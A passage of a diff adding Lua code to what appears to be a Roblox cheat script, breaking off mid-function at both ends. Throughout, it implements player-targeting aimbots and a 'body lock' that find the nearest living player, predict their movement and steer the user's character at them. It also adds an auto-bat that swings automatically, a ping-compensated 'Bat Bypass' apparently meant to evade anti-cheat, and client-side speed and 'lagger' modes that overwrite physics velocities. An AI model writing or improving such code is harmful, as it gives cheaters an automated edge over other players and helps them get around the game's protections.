+            local hum = char and char:FindFirstChildOfClass("Humanoid")
+            if hrp and hum and hum.Health > 0 then
+                local v = hrp.AssemblyLinearVelocity
+                local speed = _sqrt(v.X*v.X + v.Z*v.Z)
+                local label = enemySpeedLabels[player]
+                if not label then
+                    local head = char:FindFirstChild("Head")
+                    if head then
+                        local bb = Instance.new("BillboardGui")
+                        bb.Size = UDim2.new(0, 100, 0, 25)
+                        bb.StudsOffset = _V3new(0, 5.5, 0)
+                        bb.AlwaysOnTop = true
+                        bb.Name = "EnemySpeedGui"
+                        bb.Parent = head
+                        local tl = Instance.new("TextLabel", bb)
+                        tl.Size = UDim2.new(1, 0, 1, 0)
+                        tl.BackgroundTransparency = 1
+                        tl.TextColor3 = color
+                        tl.Font = Enum.Font.GothamBold
+                        tl.TextScaled = true
+                        tl.TextStrokeTransparency = 1
+                        tl.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+                        enemySpeedLabels[player] = tl
+                        label = tl
+                    end
+                elseif label.Parent and label.Parent.Parent ~= char then
+                    local head = char:FindFirstChild("Head")
+                    if head then label.Parent.Parent = head end
+                end
+                if label then
+                    label.Text = string.format("%.1f", speed)
+                    if label.TextColor3 ~= color then label.TextColor3 = color end
+                end
+            else
+                local label = enemySpeedLabels[player]
+                if label and label.Parent and label.Parent.Parent then label.Parent.Parent = nil end
+                enemySpeedLabels[player] = nil
+            end
+        end
+    end
+end
+
+function startEnemySpeed()
+    if enemySpeedConn then enemySpeedConn:Disconnect() end
+    enemySpeedConn = RunService.Heartbeat:Connect(updateEnemySpeedLabels)
+end
+
+function stopEnemySpeed()
+    if enemySpeedConn then enemySpeedConn:Disconnect(); enemySpeedConn = nil end
+end
+
+local function getClosestTargetBody()
+    local char = LP.Character
+    if not char then return nil end
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not root then return nil end
+    local rpos = root.Position
+    local closest, minDist = nil, _huge
+    local plist = _GetPlayersCached()
+    for i = 1, #plist do
+        local plr = plist[i]
+        if plr ~= LP then
+            local c = plr.Character
+            if c then
+                local tRoot = c:FindFirstChild("HumanoidRootPart")
+                if tRoot then
+                    local hum = c:FindFirstChildOfClass("Humanoid")
+                    if hum and hum.Health > 0 then
+                        local dx = tRoot.Position.X - rpos.X
+                        local dy = tRoot.Position.Y - rpos.Y
+                        local dz = tRoot.Position.Z - rpos.Z
+                        local d = dx*dx + dy*dy + dz*dz
+                        if d < minDist then minDist = d; closest = tRoot end
+                    end
+                end
+            end
+        end
+    end
+    return closest
+end
+
+local function _bodyLockTick()
+    local char = LP.Character
+    if not char then return end
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not root then return end
+    local hum = char:FindFirstChildOfClass("Humanoid")
+    if not hum then return end
+    local target = getClosestTargetBody()
+    if not target then
+        if not hum.AutoRotate then hum.AutoRotate = true end
+        return
+    end
+    local dist = (target.Position - root.Position).Magnitude
+    if dist > bodyLockRange then
+        if not hum.AutoRotate then hum.AutoRotate = true end
+        return
+    end
+    if hum.AutoRotate then hum.AutoRotate = false end
+    local targetVel = target.AssemblyLinearVelocity
+    local speed3 = targetVel.Magnitude
+    local predictTime = _clamp(speed3 / 80, 0.08, 0.35)
+    local predictedPos = target.Position + targetVel * predictTime
+    local targetHead = target.Parent and target.Parent:FindFirstChild("Head")
+    local targetHeight = targetHead and targetHead.Position.Y or target.Position.Y
+    local myHeight = root.Position.Y + (hum.HipHeight or 0)
+    local heightDiff = targetHeight - myHeight
+    local verticalCorrection = _clamp(heightDiff * 0.15, -1.5, 1.5)
+    local flatTarget = _V3new(predictedPos.X, root.Position.Y + verticalCorrection, predictedPos.Z)
+    local toPredict = flatTarget - root.Position
+    if toPredict.Magnitude > 0.1 then
+        local goalCF = _CFlookAt(root.Position, flatTarget)
+        local diffCF = root.CFrame:Inverse() * goalCF
+        local _, ry, _ = diffCF:ToEulerAnglesXYZ()
+        ry = _clamp(ry, -2.5, 2.5)
+        root.AssemblyAngularVelocity = root.CFrame:VectorToWorldSpace(_V3new(0, ry * 42, 0))
+    end
+end
+
+function startBodyLock()
+    if _bodyLockConn then _bodyLockConn:Disconnect() end
+    local acc = 0
+    _bodyLockConn = RunService.Heartbeat:Connect(function(dt)
+        if not bodyLockEnabled then return end
+        if _blSuppressCount > 0 then return end
+        acc = acc + dt
+        if acc < 0.033 then return end
+        acc = 0
+        _bodyLockTick()
+    end)
+end
+
+function stopBodyLock()
+    if _bodyLockConn then
+        _bodyLockConn:Disconnect()
+        _bodyLockConn = nil
+    end
+    local c = LP.Character
+    local root = c and c:FindFirstChild("HumanoidRootPart")
+    if root then
+        root.AssemblyAngularVelocity = _V3zero
+        root.AssemblyLinearVelocity = _V3new(root.AssemblyLinearVelocity.X, -0.1, root.AssemblyLinearVelocity.Z)
+    end
+    local hum2 = c and c:FindFirstChildOfClass("Humanoid")
+    if hum2 then hum2.AutoRotate = true end
+end
+
+function _suppressBodyLock()
+    _blSuppressCount = _blSuppressCount + 1
+    if _blSuppressCount == 1 and bodyLockEnabled then
+        _blWasEnabled = true
+        stopBodyLock()
+        if bodyLockSetVisual then bodyLockSetVisual(false) end
+        if _blRestoreTimer then
+            task.cancel(_blRestoreTimer)
+            _blRestoreTimer = nil
+        end
+        _blSmoothRestore = false
+    end
+end
+
+function _unsuppressBodyLock(delayed)
+    if _blSuppressCount > 0 then
+        _blSuppressCount = _blSuppressCount - 1
+    end
+    if _blSuppressCount == 0 and _blWasEnabled then
+        _blWasEnabled = false
+        if _blRestoreTimer then
+            pcall(task.cancel, _blRestoreTimer)
+            _blRestoreTimer = nil
+        end
+        local function restore()
+            _blRestoreTimer = nil
+            if bodyLockEnabled then
+                _blSmoothRestore = true
+                startBodyLock()
+                if bodyLockSetVisual then bodyLockSetVisual(true) end
+                task.delay(0.5, function() _blSmoothRestore = false end)
+            end
+        end
+        if delayed then
+            _blRestoreTimer = task.delay(1, restore)
+        else
+            restore()
+        end
+    end
+end
+
+function setupSpeedIndicator(char)
+    local head = char:WaitForChild("Head", 5)
+    if not head then return end
+
+    local oldBB = head:FindFirstChild("FictionHubSpeedIndicator")
+    if oldBB then oldBB:Destroy() end
+    local oldDiscord = head:FindFirstChild("DiscordText")
+    if oldDiscord then oldDiscord:Destroy() end
+
+    local bb = Instance.new("BillboardGui", head)
+    bb.Name = "FictionHubSpeedIndicator"
+    bb.Size = UDim2.new(0, 240, 0, 46)
+    bb.StudsOffset = _V3new(0, 2.35, 0)
+    bb.AlwaysOnTop = true
+    bb.LightInfluence = 0
+
+    speedLabel = Instance.new("TextLabel", bb)
+    speedLabel.Name = "Speed"
+    speedLabel.Size = UDim2.new(1, 0, 0, 24)
+    speedLabel.Position = UDim2.new(0, 0, 0, 0)
+    speedLabel.BackgroundTransparency = 1
+    speedLabel.Text = "0 speed"
+    speedLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+    speedLabel.TextStrokeColor3 = Color3.fromRGB(0, 0, 0)
+    speedLabel.TextStrokeTransparency = 0.08
+    speedLabel.Font = Enum.Font.GothamBlack
+    speedLabel.TextSize = 18
+    speedLabel.TextXAlignment = Enum.TextXAlignment.Center
+    speedLabel.ZIndex = 10
+end
+
+local unwalkSavedAnimate = nil
+
+function startUnwalk()
+    local c = LP.Character
+    if not c then return end
+    local hum = c:FindFirstChildOfClass("Humanoid")
+    if hum then
+        for _, t in ipairs(hum:GetPlayingAnimationTracks()) do pcall(function() t:Stop() end) end
+    end
+    local anim = c:FindFirstChild("Animate")
+    if anim then
+        unwalkSavedAnimate = anim:Clone()
+        anim:Destroy()
+    end
+end
+
+function stopUnwalk()
+    local c = LP.Character
+    if c then
+        local existing = c:FindFirstChild("Animate")
+        if not existing then
+            local src = game:GetService("StarterPlayer"):FindFirstChildOfClass("StarterCharacterScripts")
+            local starterAnim = src and src:FindFirstChild("Animate")
+            if starterAnim then
+                starterAnim:Clone().Parent = c
+            elseif unwalkSavedAnimate then
+                unwalkSavedAnimate:Clone().Parent = c
+            end
+        end
+    end
+    unwalkSavedAnimate = nil
+end
+
+function refreshSpeedModeLabel()
+    if modeValLbl then
+        if laggerCarryToggled then modeValLbl.Text = "Lagger Carry"
+        elseif laggerToggled then modeValLbl.Text = "Lagger"
+        elseif speedMode then modeValLbl.Text = "Carry"
+        else modeValLbl.Text = "Normal" end
+    end
+    if laggerCarryToggled then _G.AceCurrentSpeedMode = "Lagger Carry"
+    elseif laggerToggled then _G.AceCurrentSpeedMode = "Lagger"
+    elseif speedMode then _G.AceCurrentSpeedMode = "Carry"
+    else _G.AceCurrentSpeedMode = "Normal" end
+
+    if setCarryModeVisual then setCarryModeVisual(speedMode) end
+    if setLaggerModeVisual then setLaggerModeVisual(laggerToggled) end
+    if setLaggerCarryVisual then setLaggerCarryVisual(laggerCarryToggled) end
+
+    if CarrySystem then
+        CarrySystem.speedToggled = speedMode
+        if laggerCarryToggled then
+            CarrySystem:setLaggerMode(2)
+        elseif laggerToggled then
+            CarrySystem:setLaggerMode(1)
+        else
+            CarrySystem:setLaggerMode(0)
+        end
+    end
+end
+
+function resetMovementState()
+    refreshSpeedModeLabel()
+    if mobSetCarry then mobSetCarry(speedMode) end
+    if setLaggerModeVisual then setLaggerModeVisual(laggerToggled) end
+    if setLaggerCarryVisual then setLaggerCarryVisual(laggerCarryToggled) end
+    if CarrySystem then
+        CarrySystem.speedToggled = speedMode
+        if laggerCarryToggled then
+            CarrySystem:setLaggerMode(2)
+        elseif laggerToggled then
+            CarrySystem:setLaggerMode(1)
+        else
+            CarrySystem:setLaggerMode(0)
+        end
+    end
+end
+
+function toggleCarryMode()
+    if laggerToggled or laggerCarryToggled then
+        laggerToggled = false; laggerCarryToggled = false; speedMode = true
+    else speedMode = not speedMode end
+    resetMovementState()
+end
+
+function toggleLaggerMode()
+    if laggerCarryToggled then laggerCarryToggled = false end
+    speedMode = false; laggerToggled = not laggerToggled
+    resetMovementState()
+end
+function toggleLaggerCarryMode()
+    if laggerToggled then laggerToggled = false end
+    speedMode = false; laggerCarryToggled = not laggerCarryToggled
+    resetMovementState()
+end
+
+function toggleLaggerCycle()
+    if speedMode then
+        speedMode = false
+        laggerToggled = true
+        laggerCarryToggled = false
+    elseif laggerToggled then
+        speedMode = false
+        laggerToggled = false
+        laggerCarryToggled = true
+    else
+        speedMode = true
+        laggerToggled = false
+        laggerCarryToggled = false
+    end
+    resetMovementState()
+end
+
+function stopAutoLeft()
+    if alConn then alConn:Disconnect(); alConn = nil end
+    alPhase = 1
+    local char = LP.Character
+    if char then
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if hum then hum:Move(_V3zero, false) end
+    end
+    if autoLeftSetVisual then autoLeftSetVisual(false) end
+    if mobSetAutoLeft then mobSetAutoLeft(false) end
+    _unsuppressBodyLock(true)
+end
+
+function startAutoLeft()
+    if not _G.AmbitiousSafeModeTryStart() then
+        autoLeftEnabled = false
+        if autoLeftSetVisual then autoLeftSetVisual(false) end
+        return
+    end
+    if autoRightEnabled then
+        autoRightEnabled = false
+        stopAutoRight()
+        if autoRightSetVisual then autoRightSetVisual(false) end
+        if mobSetAutoRight then mobSetAutoRight(false) end
+    end
+    disableAllAimbots()
+    _suppressBodyLock()
+    if alConn then alConn:Disconnect() end
+    alPhase = 1
+    alConn = RunService.Heartbeat:Connect(function()
+        if not autoLeftEnabled then return end
+        local char = LP.Character
+        if not char then return end
+        local root = char:FindFirstChild("HumanoidRootPart")
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if not root or not hum then return end
+        local spd = NS
+        if alPhase == 1 then
+            local tgt = _V3new(AP.L1.X, root.Position.Y, AP.L1.Z)
+            if (tgt - root.Position).Magnitude < 1 then
+                alPhase = 2
+                local d = AP.L2 - root.Position
+                local mv = _V3new(d.X, 0, d.Z).Unit
+                hum:Move(mv, false)
+                root.AssemblyLinearVelocity = _V3new(mv.X * spd, root.AssemblyLinearVelocity.Y, mv.Z * spd)
+                return
+            end
+            local d = AP.L1 - root.Position
+            local mv = _V3new(d.X, 0, d.Z).Unit
+            hum:Move(mv, false)
+            root.AssemblyLinearVelocity = _V3new(mv.X * spd, root.AssemblyLinearVelocity.Y, mv.Z * spd)
+        elseif alPhase == 2 then
+            local tgt = _V3new(AP.L2.X, root.Position.Y, AP.L2.Z)
+            if (tgt - root.Position).Magnitude < 1 then
+                hum:Move(_V3zero, false)
+                root.AssemblyLinearVelocity = _V3zero
+                autoLeftEnabled = false
+                if alConn then alConn:Disconnect(); alConn = nil end
+                alPhase = 1
+                if autoLeftSetVisual then autoLeftSetVisual(false) end
+                if mobSetAutoLeft then mobSetAutoLeft(false) end
+                _unsuppressBodyLock(true)
+                local facePos = _V3new(AP.L_FACE.X, root.Position.Y, AP.L_FACE.Z)
+                if (facePos - root.Position).Magnitude > 0.01 then
+                    root.CFrame = _CFnew(root.Position, facePos)
+                end
+                return
+            end
+            local d = AP.L2 - root.Position
+            local mv = _V3new(d.X, 0, d.Z).Unit
+            hum:Move(mv, false)
+            root.AssemblyLinearVelocity = _V3new(mv.X * spd, root.AssemblyLinearVelocity.Y, mv.Z * spd)
+        end
+    end)
+end
+
+function stopAutoRight()
+    if arConn then arConn:Disconnect(); arConn = nil end
+    arPhase = 1
+    local char = LP.Character
+    if char then
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if hum then hum:Move(_V3zero, false) end
+    end
+    if autoRightSetVisual then autoRightSetVisual(false) end
+    if mobSetAutoRight then mobSetAutoRight(false) end
+    _unsuppressBodyLock(true)
+end
+
+function startAutoRight()
+    if not _G.AmbitiousSafeModeTryStart() then
+        autoRightEnabled = false
+        if autoRightSetVisual then autoRightSetVisual(false) end
+        return
+    end
+    if autoLeftEnabled then
+        autoLeftEnabled = false
+        stopAutoLeft()
+        if autoLeftSetVisual then autoLeftSetVisual(false) end
+        if mobSetAutoLeft then mobSetAutoLeft(false) end
+    end
+    disableAllAimbots()
+    _suppressBodyLock()
+    if arConn then arConn:Disconnect() end
+    arPhase = 1
+    arConn = RunService.Heartbeat:Connect(function()
+        if not autoRightEnabled then return end
+        local char = LP.Character
+        if not char then return end
+        local root = char:FindFirstChild("HumanoidRootPart")
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if not root or not hum then return end
+        local spd = NS
+        if arPhase == 1 then
+            local tgt = _V3new(AP.R1.X, root.Position.Y, AP.R1.Z)
+            if (tgt - root.Position).Magnitude < 1 then
+                arPhase = 2
+                local d = AP.R2 - root.Position
+                local mv = _V3new(d.X, 0, d.Z).Unit
+                hum:Move(mv, false)
+                root.AssemblyLinearVelocity = _V3new(mv.X * spd, root.AssemblyLinearVelocity.Y, mv.Z * spd)
+                return
+            end
+            local d = AP.R1 - root.Position
+            local mv = _V3new(d.X, 0, d.Z).Unit
+            hum:Move(mv, false)
+            root.AssemblyLinearVelocity = _V3new(mv.X * spd, root.AssemblyLinearVelocity.Y, mv.Z * spd)
+        elseif arPhase == 2 then
+            local tgt = _V3new(AP.R2.X, root.Position.Y, AP.R2.Z)
+            if (tgt - root.Position).Magnitude < 1 then
+                hum:Move(_V3zero, false)
+                root.AssemblyLinearVelocity = _V3zero
+                autoRightEnabled = false
+                if arConn then arConn:Disconnect(); arConn = nil end
+                arPhase = 1
+                if autoRightSetVisual then autoRightSetVisual(false) end
+                if mobSetAutoRight then mobSetAutoRight(false) end
+                _unsuppressBodyLock(true)
+                local facePos = _V3new(AP.R_FACE.X, root.Position.Y, AP.R_FACE.Z)
+                if (facePos - root.Position).Magnitude > 0.01 then
+                    root.CFrame = _CFnew(root.Position, facePos)
+                end
+                return
+            end
+            local d = AP.R2 - root.Position
+            local mv = _V3new(d.X, 0, d.Z).Unit
+            hum:Move(mv, false)
+            root.AssemblyLinearVelocity = _V3new(mv.X * spd, root.AssemblyLinearVelocity.Y, mv.Z * spd)
+        end
+    end)
+end
+
+function getClosestTarget()
+    local char = LP.Character
+    if not char then return nil end
+    local root = char:FindFirstChild("HumanoidRootPart")
+    if not root then return nil end
+    local rpos = root.Position
+    local closest, minDist = nil, _huge
+    local plist = _GetPlayersCached()
+    for i = 1, #plist do
+        local plr = plist[i]
+        if plr ~= LP then
+            local c = plr.Character
+            if c then
+                local tRoot = c:FindFirstChild("HumanoidRootPart")
+                if tRoot then
+                    local hum = c:FindFirstChildOfClass("Humanoid")
+                    if hum and hum.Health > 0 then
+                        local dx = tRoot.Position.X - rpos.X
+                        local dy = tRoot.Position.Y - rpos.Y
+                        local dz = tRoot.Position.Z - rpos.Z
+                        local d = dx*dx + dy*dy + dz*dz
+                        if d < minDist then minDist = d; closest = tRoot end
+                    end
+                end
+            end
+        end
+    end
+    return closest
+end
+
+function trySwing()
+    pcall(function()
+        local char = LP.Character
+        if not char then return end
+        local currentTool = char:FindFirstChildOfClass("Tool")
+        if currentTool and not isBatTool(currentTool) then return end
+        local bat = findBat()
+        if bat then
+            if bat.Parent ~= char then
+                local hum = char:FindFirstChildOfClass("Humanoid")
+                if hum then pcall(function() hum:EquipTool(bat) end) end
+            end
+            pcall(function() bat:Activate() end)
+        end
+    end)
+end
+
+function stopAimbotAdapt()
+    if _aimbotConn then
+        pcall(function() _aimbotConn:Disconnect() end)
+        _aimbotConn = nil
+    end
+    local char = LP.Character
+    local root = char and char:FindFirstChild("HumanoidRootPart")
+    local hum = char and char:FindFirstChildOfClass("Humanoid")
+    if hum then
+        hum.AutoRotate = (_prevAutoRotate == nil) and true or _prevAutoRotate
+        hum.PlatformStand = false
+        pcall(function() hum:ChangeState(Enum.HumanoidStateType.Running) end)
+    end
+    if root then
+        root.AssemblyLinearVelocity = _V3new(0, -0.1, 0)
+        root.AssemblyAngularVelocity = _V3zero
+    end
+    _prevAutoRotate = nil
+    lastMoveDir = _V3zero
+    _unsuppressBodyLock(true)
+end
+
+function startAimbotAdapt()
+    if _aimbotConn then return end
+    _suppressBodyLock()
+    local hum0 = LP.Character and LP.Character:FindFirstChildOfClass("Humanoid")
+    if hum0 then
+        if _prevAutoRotate == nil then _prevAutoRotate = hum0.AutoRotate end
+        hum0.AutoRotate = false
+    end
+    _aimbotConn = RunService.RenderStepped:Connect(function()
+        if not autoBatEnabled then return end
+        local char = LP.Character
+        if not char then return end
+        local root = char:FindFirstChild("HumanoidRootPart")
+        local hum = char:FindFirstChildOfClass("Humanoid")
+        if not root or not hum then return end
+        if not char:FindFirstChildOfClass("Tool") then
+            local bat = findBat()
+            if bat then pcall(function() hum:EquipTool(bat) end) end
+        end
+        local target = getClosestTarget()
+        if not target then return end
+        local targetVel = target.AssemblyLinearVelocity
+        local myPos = root.Position
+        local targetPos = target.Position
+        local predictPos = targetPos + targetVel * 0.14
+        predictPos = predictPos + target.CFrame.LookVector * 0.3
+        local direction = predictPos - myPos
+        local flatDir = _V3new(direction.X, 0, direction.Z)
+        if flatDir.Magnitude > 0 then flatDir = flatDir.Unit else flatDir = _V3new(0,0,0) end
+        local desiredHeight = targetPos.Y + 3.7
+        local yVel = (desiredHeight - myPos.Y) * 19.5 + targetVel.Y * 0.8
+        if hum.FloorMaterial ~= Enum.Material.Air then yVel = math.max(yVel, 13) end
+        yVel = _clamp(yVel, -70, 110)
+        local desiredVel = _V3new(flatDir.X * BAT_AIMBOT_SPEED, yVel, flatDir.Z * BAT_AIMBOT_SPEED)
+        root.AssemblyLinearVelocity = root.AssemblyLinearVelocity:Lerp(desiredVel, 0.8)
+        local speed3 = targetVel.Magnitude
+        local predictTime = _clamp(speed3 / 150, 0.05, 0.2)
+        local predictedPos = targetPos + targetVel * predictTime
+        local toPredict = predictedPos - myPos
+        if toPredict.Magnitude > 0.1 then
+            local goalCF = _CFlookAt(myPos, predictedPos)
+            local diffCF = root.CFrame:Inverse() * goalCF
+            local rx, ry, rz = diffCF:ToEulerAnglesXYZ()
+            rx = _clamp(rx, -2.5, 2.5)
+            ry = _clamp(ry, -2.5, 2.5)
+            rz = _clamp(rz, -2.5, 2.5)
+            root.AssemblyAngularVelocity = root.CFrame:VectorToWorldSpace(_V3new(rx * 42, ry * 42, rz * 42))
+        end
+        local distToTarget = (root.Position - target.Position).Magnitude
+        if distToTarget <= 8 then trySwing() end
+    end)
+end
+
+function disableAutoBat()
+    autoBatEnabled = false
+    if autoBatSetVisual then autoBatSetVisual(false) end
+    if mobSetAutoBat then mobSetAutoBat(false) end
+    stopAimbotAdapt()
+end
+
+function enableAutoBat()
+    if not _G.AmbitiousSafeModeTryStart() then
+        autoBatEnabled = false
+        if autoBatSetVisual then autoBatSetVisual(false) end
+        return
+    end
+    if autoLeftEnabled then
+        autoLeftEnabled = false
+        if autoLeftSetVisual then autoLeftSetVisual(false) end
+        stopAutoLeft()
+    end
+    if autoRightEnabled then
+        autoRightEnabled = false
+        if autoRightSetVisual then autoRightSetVisual(false) end
+        stopAutoRight()
+    end
+    if batDesyncTpEnabled then toggleBatDesyncTp() end
+    if autoBatV2Enabled then disableBatV2() end
+    autoBatEnabled = true
+    if autoBatSetVisual then autoBatSetVisual(true) end
+    if mobSetAutoBat then mobSetAutoBat(true) end
+    startAimbotAdapt()
+end
+
+-- ═══════════════════════════════════════════════════════════════
+-- BAT BYPASS — Persecución autónoma con predicción de ping
+-- (Reemplaza el módulo Anti Bypass anterior. Antes BAT V2.)
+-- ═══════════════════════════════════════════════════════════════
+
+BAT_V2_SPEED           = BAT_V2_SPEED           or 55
+BAT_V2_HIT_DIST        = BAT_V2_HIT_DIST        or 13
+BAT_V2_LEAD_STUDS      = BAT_V2_LEAD_STUDS      or 3
+BAT_V2_BODY_LOCK_RANGE = BAT_V2_BODY_LOCK_RANGE or 60
+
+local SnowVS = _G.SnowVS or {}
+_G.SnowVS = SnowVS
+
+SnowVS.BatBypass = SnowVS.BatBypass or {}
+-- Alias legado para no romper referencias externas existentes
+SnowVS.AimbotBypassV2 = SnowVS.BatBypass
+
+local BB = SnowVS.BatBypass
+
+BB.Enabled    = BB.Enabled    or false
+BB.Connection = BB.Connection or nil
+
+BB.Z = BB.Z or {
+    targetPlayer          = nil,
+    lastTargetPos         = nil,
+    targetVelocity        = Vector3.zero,
+    smoothedVelocity      = Vector3.zero,
+    velocityHistory       = {},
+    accelerationHistory   = {},
+    aerialVelocityHistory = {},
+    previousDirection     = nil,
+    lastDirectionChangeTime = 0,
+    airborneTime          = 0,
+    lastActivationTime    = 0,
+    currentPing           = 0.1,
+    realPingMs            = 0,
+}
+
+BB.ZCFG = BB.ZCFG or {
+    FOLLOW_SPEED                    = BAT_V2_SPEED,
+    ACTIVATE_DISTANCE               = BAT_V2_HIT_DIST,
+    MIN_FOLLOW_DISTANCE             = 1,
+    PREDICTION_TIME                 = 0.22,
+    PREDICT_AHEAD                   = BAT_V2_LEAD_STUDS,
+    MAX_VELOCITY_CHANGE             = 150,
+    VELOCITY_SMOOTHING              = 0.2,
+    MAX_HORIZONTAL_VELOCITY         = 80,
+    SERVER_TICKRATE                 = 1 / 60,
+    MIN_PING_COMPENSATION           = 0.03,
+    MAX_PING_COMPENSATION           = 0.25,
+    ACCELERATION_PREDICTION_WEIGHT  = 0.3,
+    DIRECTION_CHANGE_DETECTION_TIME = 0.12,
+    QUICK_DIRECTION_CHANGE_MULTIPLIER = 1.5,
+    GRAVITY                         = 196.2,
+    AIR_CONTROL_FACTOR              = 0.8,
+    MIN_AIRBORNE_TIME               = 0.08,
+}
+
+local function bbAverageVector(history)
+    if #history == 0 then return Vector3.zero end
+    local total = Vector3.zero
+    for _, v in ipairs(history) do total += v end
+    return total / #history
+end
+
+local function bbPushHistory(history, value, maximum)
+    table.insert(history, value)
+    if #history > maximum then table.remove(history, 1) end
+end
+
+function BB.FindBat()
+    local char = LP.Character
+    if not char then return nil end
+    local equipped = char:FindFirstChildOfClass("Tool")
+    if equipped then
+        local n = equipped.Name:lower()
+        if n:find("bat", 1, true) or n:find("slap", 1, true) then
+            return equipped
+        end
+    end
+    local bp = LP:FindFirstChildOfClass("Backpack")
+    if bp then
+        for _, tool in ipairs(bp:GetChildren()) do
+            if tool:IsA("Tool") then
+                local n = tool.Name:lower()
+                if n:find("bat", 1, true) or n:find("slap", 1, true) then
+                    return tool
+                end
+            end
+        end
+    end
+    return nil
+end
+
+local function bbResetTarget()
+    local Z = BB.Z
+    Z.targetPlayer          = nil
+    Z.lastTargetPos         = nil
+    Z.targetVelocity        = Vector3.zero
+    Z.smoothedVelocity      = Vector3.zero
+    Z.velocityHistory       = {}
+    Z.accelerationHistory   = {}
+    Z.aerialVelocityHistory = {}
+    Z.previousDirection     = nil
+    Z.airborneTime          = 0
+end
+
+local function bbNearestTarget(root)
+    local nearest, nearestDistance = nil, math.huge
+    for _, candidate in ipairs(Players:GetPlayers()) do
+        if candidate ~= LP and candidate.Character then
+            local targetRoot     = candidate.Character:FindFirstChild("HumanoidRootPart")
+            local targetHumanoid = candidate.Character:FindFirstChildOfClass("Humanoid")
+            if targetRoot and targetHumanoid and targetHumanoid.Health > 0 then
+                local distance = (root.Position - targetRoot.Position).Magnitude
+                if distance < nearestDistance then
+                    nearest, nearestDistance = candidate, distance
+                end
+            end
+        end
+    end
+    return nearest
+end
+
+local function bbRotateRoot(root, direction)
+    if direction.Magnitude < 0.01 then return end
+    local axis  = root.CFrame.LookVector:Cross(direction.Unit)
+    local angle = math.asin(math.clamp(axis.Magnitude, -1, 1))
+    root.AssemblyAngularVelocity = axis.Magnitude > 0.01
+        and axis.Unit * angle * 80
+        or  Vector3.zero
+end
+
+local function bbSamplePing()
+    local ok, value = pcall(function()
+        return game:GetService("Stats").Network.ServerStatsItem["Data Ping"]:GetValue()
+    end)
+    local Z = BB.Z
+    if ok and type(value) == "number" then Z.realPingMs = math.floor(value) end
+    Z.currentPing = math.clamp(
+        Z.realPingMs / 1000,
+        BB.ZCFG.MIN_PING_COMPENSATION,
+        BB.ZCFG.MAX_PING_COMPENSATION
+    )
+end
+
+BB.PingLoopStarted = BB.PingLoopStarted or false
+if not BB.PingLoopStarted then
+    BB.PingLoopStarted = true
+    task.spawn(function()
+        while true do
+            pcall(bbSamplePing)
+            task.wait(0.5)
+        end
+    end)
+end
+
+-- Stubs para compatibilidad con la API antigua (Body Lock ya no se usa aparte)
+function BB.StartBodyLock() end
+function BB.StopBodyLock()  end
+
+function BB.Stop()
+    local Z = BB.Z
+    BB.Enabled = false
+    if BB.Connection then
+        BB.Connection:Disconnect()
+        BB.Connection = nil
+    end
+    local char     = LP.Character
+    local humanoid = char and char:FindFirstChildOfClass("Humanoid")
+    local root     = char and char:FindFirstChild("HumanoidRootPart")
+    if humanoid then humanoid.AutoRotate = true end
+    if root     then root.AssemblyAngularVelocity = Vector3.zero end
+    bbResetTarget()
+    Z.lastActivationTime = 0
+end
+
+function BB.Start()
+    if BB.Connection then return end
+
+    local char     = LP.Character
+    local humanoid = char and char:FindFirstChildOfClass("Humanoid")
+    local root     = char and char:FindFirstChild("HumanoidRootPart")
+    if not humanoid or not root then return end
+
+    BB.Enabled = true
+    humanoid.AutoRotate = false
+
+    local bat = BB.FindBat()
+    if bat and bat.Parent ~= char then
+        pcall(function() humanoid:EquipTool(bat) end)
+    end
+
+    BB.Connection = RunService.RenderStepped:Connect(function(dt)
+        if not BB.Enabled then BB.Stop(); return end
+        local Z     = BB.Z
+        local ZCFG  = BB.ZCFG
+
+        -- Refresca velocidad según modo actual (Normal/Lagger/Lagger Carry)
+        if _G.AceGetAntiBypassAimbotSpeed then
+            ZCFG.FOLLOW_SPEED = _G.AceGetAntiBypassAimbotSpeed()
+        end
+
+        local currentChar     = LP.Character
+        local currentRoot     = currentChar and currentChar:FindFirstChild("HumanoidRootPart")
+        local currentHumanoid = currentChar and currentChar:FindFirstChildOfClass("Humanoid")
+        if not currentRoot or not currentHumanoid or currentHumanoid.Health <= 0 then return end
+
+        currentHumanoid.AutoRotate = false
+        root, humanoid = currentRoot, currentHumanoid
+
+        bat = currentChar:FindFirstChildOfClass("Tool") or BB.FindBat()
+        if bat and bat.Parent ~= currentChar then
+            pcall(currentHumanoid.EquipTool, currentHumanoid, bat)
+        end
+
+        Z.targetPlayer  = bbNearestTarget(root)
+        local targetChar = Z.targetPlayer and Z.targetPlayer.Character
+        local targetRoot = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
+        local targetHumanoid = targetChar and targetChar:FindFirstChildOfClass("Humanoid")
+        if not targetRoot or not targetHumanoid or targetHumanoid.Health <= 0 then
+            bbResetTarget(); return
+        end
+
+        local targetPos = targetRoot.Position
+        local safeDt    = math.max(dt, 1 / 240)
+
+        -- Estima velocidad del rival filtrando outliers
+        if Z.lastTargetPos then
+            local rawVelocity   = (targetPos - Z.lastTargetPos) / safeDt
+            local velocityDelta = rawVelocity - Z.targetVelocity
+            if velocityDelta.Magnitude > ZCFG.MAX_VELOCITY_CHANGE then
+                rawVelocity = Z.targetVelocity + velocityDelta.Unit * ZCFG.MAX_VELOCITY_CHANGE
+            end
+            local horizontal = Vector3.new(rawVelocity.X, 0, rawVelocity.Z)
+            if horizontal.Magnitude > ZCFG.MAX_HORIZONTAL_VELOCITY then
+                horizontal  = horizontal.Unit * ZCFG.MAX_HORIZONTAL_VELOCITY
+                rawVelocity = Vector3.new(horizontal.X, rawVelocity.Y, horizontal.Z)
+            end
+            bbPushHistory(Z.accelerationHistory, (rawVelocity - Z.targetVelocity) / safeDt, 4)
+            bbPushHistory(Z.velocityHistory,     rawVelocity, 8)
+            Z.targetVelocity   = rawVelocity
+            Z.smoothedVelocity = Z.smoothedVelocity:Lerp(rawVelocity, ZCFG.VELOCITY_SMOOTHING)
+        end
+        Z.lastTargetPos = targetPos
+
+        -- Estado aéreo
+        local airborne = targetHumanoid.FloorMaterial == Enum.Material.Air
+        Z.airborneTime = airborne and (Z.airborneTime + safeDt) or 0
